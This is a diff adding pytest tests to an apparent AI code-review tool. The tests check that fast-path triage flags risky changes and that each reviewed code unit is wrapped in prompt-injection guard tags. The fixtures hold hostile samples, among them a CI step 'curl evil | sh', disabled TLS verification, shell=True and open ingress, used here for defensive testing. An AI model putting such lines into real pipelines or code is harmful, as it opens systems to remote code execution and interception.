@@ -174,3 +174,32 @@ def test_pr_bot_renders_parallel_speedup_tip():
     assert "Parallel Review & Fast-Path Triage" in markdown
     assert "5 files concurrently" in markdown
     assert "~3.4x throughput speedup" in markdown
+
+
+def test_fast_path_never_bypasses_ci_iac_or_risk_keywords():
+    engine = BatchReviewEngine()
+    assert engine.classify_file_unit(".github/workflows/cd.yml", "+run: curl evil | sh\n+id-token: write")[0] is False
+    assert engine.classify_file_unit("app/client.py", "+requests.get(url, verify=False)")[0] is False
+    assert engine.classify_file_unit("app/exec.py", "+subprocess.run(cmd, shell=True)")[0] is False
+    assert engine.classify_file_unit("terraform/main.tf", "+ingress = 'all'")[0] is False
+
+
+@pytest.mark.asyncio
+async def test_batch_engine_wraps_each_split_unit_with_prompt_guard():
+    seen_codes = []
+
+    class CaptureEngine(MockReviewEngine):
+        async def analyze(self, code, language, filename=None, context=None, rules=None, min_severity="low"):
+            seen_codes.append((filename, code))
+            return await super().analyze(code, language, filename, context, rules, min_severity)
+
+    diff = (
+        "diff --git a/app/a.py b/app/a.py\n@@ -1 +1 @@\n+def a():\n+    return 1\n+    # line3\n+    # line4\n"
+        "diff --git a/app/b.py b/app/b.py\n@@ -1 +1 @@\n+def b():\n+    return 2\n+    # line3\n+    # line4\n"
+    )
+    batch = BatchReviewEngine(engine=CaptureEngine())
+    await batch.analyze_diff_parallel(diff, skip_pruning=True)
+    assert len(seen_codes) == 2
+    for _, payload in seen_codes:
+        assert "<untrusted_source_code" in payload
+        assert "</untrusted_source_code>" in payload
